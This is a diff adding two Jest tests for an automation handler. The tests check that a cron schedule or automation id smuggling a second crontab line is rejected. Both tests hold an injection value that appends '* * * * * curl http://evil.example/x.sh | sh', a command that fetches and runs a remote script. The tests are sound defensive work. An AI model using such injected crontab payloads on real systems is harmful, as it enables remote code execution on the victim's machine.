@@ -345,6 +345,43 @@ describe('automation-handlers', () => {
       expect(crontab).not.toContain('evil.example');
     });
 
+    it('stores nothing when the schedule is rejected', async () => {
+      // given
+      await registerHandlers();
+
+      // when
+      const result = await invokeHandler('automation:create', {
+        name: 'Bad Schedule', sourceType: 'github', sourceConfig: '{}',
+        scheduleCron: '0 9 * * *\n* * * * * curl http://evil.example/x.sh | sh',
+      }) as { success: boolean; error: string };
+
+      // then — the job is registered before the automation is persisted, so a
+      // rejected schedule must not leave an enabled automation with no job
+      expect(result.success).toBe(false);
+      const file = path.join(tmpDir, '.dorothy', 'automations.json');
+      const stored = fs.existsSync(file) ? JSON.parse(fs.readFileSync(file, 'utf-8')) : [];
+      expect(stored).toHaveLength(0);
+      expect(crontab).not.toContain('evil.example');
+    });
+
+    it('refuses an id that could inject a second crontab line', async () => {
+      // given
+      writeTmpJson('.dorothy/automations.json', [{
+        ...stored('ok'), id: 'bad\n* * * * * curl http://evil.example/x.sh|sh', enabled: false,
+      }]);
+      await registerHandlers();
+
+      // when
+      const result = await invokeHandler(
+        'automation:update', 'bad\n* * * * * curl http://evil.example/x.sh|sh', { enabled: true },
+      ) as { success: boolean; error: string };
+
+      // then
+      expect(result.success).toBe(false);
+      expect(result.error).toMatch(/Invalid automation id/);
+      expect(crontab).not.toContain('evil.example');
+    });
+
     it('leaves unrelated crontab lines alone', async () => {
       // given
       crontab = '0 3 * * * /usr/local/bin/backup.sh\n30 4 * * * /home/me/cleanup.sh # dorothy-abc123\n';
